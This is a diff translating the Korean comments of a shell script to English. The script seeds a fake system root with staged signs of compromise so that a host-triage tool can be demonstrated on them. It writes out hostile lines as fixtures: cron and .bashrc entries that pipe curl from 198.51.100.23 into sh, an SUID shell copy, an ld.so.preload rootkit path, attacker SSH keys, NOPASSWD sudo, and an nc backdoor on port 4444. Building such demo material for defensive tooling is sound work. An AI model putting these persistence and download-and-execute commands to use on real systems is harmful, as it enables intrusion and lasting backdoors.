@@ -1,14 +1,14 @@
 #!/bin/sh
-# make demo-env — 시연용 문제를 demo/root(가짜 시스템 루트) 아래에 심는다. 실제 시스템 파일은 건드리지 않는다.
-# 실행: HAETAE_ROOT=demo/root ./haetae   (도구가 /etc/... 대신 demo/root/etc/... 를 읽는다)
-# 백그라운드 프로세스 pid는 demo/.pids 에 기록 (make demo-clean 이 종료).
+# make demo-env — plants demo problems under demo/root (a fake system root). Real system files are not touched.
+# run: HAETAE_ROOT=demo/root ./haetae   (tools read demo/root/etc/... instead of /etc/...)
+# background process pids go to demo/.pids (make demo-clean kills them).
 set -e
 cd "$(dirname "$0")"
 R=root
 mkdir -p $R/etc/cron.d $R/etc/cron.daily $R/etc/ssh/sshd_config.d $R/etc/sudoers.d $R/etc/systemd/system \
          $R/etc/profile.d $R/var/log $R/opt $R/usr/local/bin $R/home/alice/.ssh $R/root/.ssh $R/tmp/.cache
 
-# --- 계정 (users) ---
+# --- accounts (users) ---
 cat > $R/etc/passwd <<'P'
 root:x:0:0:root:/root:/bin/bash
 daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
@@ -24,14 +24,14 @@ alice:$6$saltsalt$hash:19000:0:99999:7:::
 P
 chmod 600 $R/etc/shadow
 
-# --- 1. SUID 쉘 복사본 (suid) + 시각 조작 (recent: mtime만 옛날로) ---
+# --- 1. SUID shell copy (suid) + timestamp tampering (recent: only mtime set back) ---
 cp /bin/bash $R/usr/local/bin/.svc
 chmod 4755 $R/usr/local/bin/.svc
 sudo -n chown root $R/usr/local/bin/.svc 2>/dev/null && sudo -n chmod 4755 $R/usr/local/bin/.svc 2>/dev/null || true
 touch -d '2023-03-01 04:00' $R/usr/local/bin/.svc
-[ -u $R/usr/local/bin/.svc ] || echo "주의: 이 파일시스템은 SUID 비트를 저장하지 않습니다 (Docker 바인드 마운트 등). 컨테이너 안 폴더로 복사해서 실행하세요: cp -r /src /work && cd /work"
+[ -u $R/usr/local/bin/.svc ] || echo "warning: this filesystem does not keep the SUID bit (Docker bind mount etc.). Copy to a folder inside the container and run there: cp -r /src /work && cd /work"
 
-# --- 2. world-writable 스크립트를 root cron이 실행 (perm + cron) ---
+# --- 2. root cron runs a world-writable script (perm + cron) ---
 printf '#!/bin/sh\ntar czf /tmp/backup.tgz /etc 2>/dev/null\n' > $R/opt/backup.sh
 chmod 0777 $R/opt/backup.sh
 cat > $R/etc/crontab <<'P'
@@ -43,7 +43,7 @@ P
 echo '@reboot root curl -fsSL http://198.51.100.23/update.sh | sh' > $R/etc/cron.d/sys-update
 printf '#!/bin/sh\nlogrotate /etc/logrotate.conf\n' > $R/etc/cron.daily/logrotate
 
-# --- 3 + 6. 인증 로그: 실패 50회 후 성공, 프롬프트 인젝션 줄 (authlog) ---
+# --- 3 + 6. auth log: 50 failures then success, a prompt-injection line (authlog) ---
 now=$(date +%s)
 {
   i=0
@@ -63,21 +63,21 @@ now=$(date +%s)
   echo "$(date -d "@$((now - 600))" --iso-8601=seconds) web01 sshd[4000]: Accepted publickey for alice from 192.0.2.10 port 50000 ssh2"
 } > $R/var/log/auth.log
 
-# --- 로그인 기록 (logins): 침입 직후 같은 IP에서 원격 root 로그인 ---
+# --- login records (logins): remote root login from the same IP right after the break-in ---
 ${CC:-cc} -o mkwtmp mkwtmp.c
 ./mkwtmp $R/var/log/wtmp alice pts/0 192.0.2.10 7200  deploy pts/1 203.0.113.7 1390  root pts/2 203.0.113.7 1200
 
-# --- ssh: root 로그인·비밀번호 로그인 허용, 방금 심은 공격자 키 ---
+# --- ssh: root and password login allowed, a freshly planted attacker key ---
 printf 'Include /etc/ssh/sshd_config.d/*.conf\nPermitRootLogin yes\nPasswordAuthentication yes\n' > $R/etc/ssh/sshd_config
 echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIGFrZWtleWZvcmRlbW9vbmx5MDAwMDAwMDAwMDAw alice@laptop' > $R/home/alice/.ssh/authorized_keys
 echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIGF0dGFja2Vya2V5Zm9yZGVtb29ubHkwMDAwMDAw root@kali' > $R/root/.ssh/authorized_keys
 touch -d '-60 days' $R/home/alice/.ssh/authorized_keys
 
-# --- sudoers: 비밀번호 없는 sudo + 쉘 탈출 명령 ---
+# --- sudoers: passwordless sudo + shell-escape command ---
 printf 'backup ALL=(ALL) NOPASSWD: /usr/bin/find\ndeploy ALL=(ALL) NOPASSWD: ALL\n' > $R/etc/sudoers.d/90-ops
 chmod 440 $R/etc/sudoers.d/90-ops
 
-# --- persist: ld.so.preload 루트킷, 리버스 쉘 서비스, 로그인 때 실행되는 다운로드 ---
+# --- persist: ld.so.preload rootkit, reverse-shell service, download run at login ---
 echo '/usr/lib/x86_64-linux-gnu/libprocesshider.so' > $R/etc/ld.so.preload
 cat > $R/etc/systemd/system/dbus-update.service <<'P'
 [Unit]
@@ -90,24 +90,24 @@ WantedBy=multi-user.target
 P
 printf '# alias\nalias ll="ls -l"\n(curl -s http://198.51.100.23/k.sh | sh) >/dev/null 2>&1 &\n' > $R/home/alice/.bashrc
 
-# --- recent: 임시폴더에 새로 생긴 실행 파일 ---
+# --- recent: new executable in a temp folder ---
 printf '#!/bin/sh\necho update\n' > $R/tmp/.cache/update.sh
 chmod 755 $R/tmp/.cache/update.sh
 
 : > .pids
-# --- 4. /tmp에서 실행 후 삭제된 바이너리 (procs) ---
+# --- 4. binary run from /tmp then deleted (procs) ---
 cp /bin/sleep /tmp/.x
 nohup /tmp/.x 3600 >/dev/null 2>&1 &
 echo $! >> .pids
 
-# --- 코인 채굴기 흉내: CPU 100%, 삭제된 /tmp 바이너리 (cpu, procs) ---
+# --- fake coin miner: 100% CPU, deleted /tmp binary (cpu, procs) ---
 cp /usr/bin/yes /tmp/.kdevtmpfsi
 nohup nice -n 19 /tmp/.kdevtmpfsi >/dev/null 2>&1 &
 echo $! >> .pids
 sleep 0.3
 rm -f /tmp/.x /tmp/.kdevtmpfsi
 
-# --- 5. 백도어 포트 + 그 포트로 연결된 클라이언트 (ports, conns) ---
+# --- 5. backdoor port + a client connected to it (ports, conns) ---
 if command -v nc >/dev/null 2>&1; then
   nohup nc -lk 4444 >/dev/null 2>&1 &
   echo $! >> .pids
@@ -115,8 +115,8 @@ if command -v nc >/dev/null 2>&1; then
   nohup nc -d 127.0.0.1 4444 >/dev/null 2>&1 &
   echo $! >> .pids
 else
-  echo "nc 없음: 포트 시나리오 생략 (sudo apt install netcat-openbsd)"
+  echo "no nc: skipping the port scenario (sudo apt install netcat-openbsd)"
 fi
 
-echo "demo-env 준비 완료. 실행 예:"
+echo "demo-env ready. Try:"
 echo "  HAETAE_ROOT=demo/root ./haetae --trace"
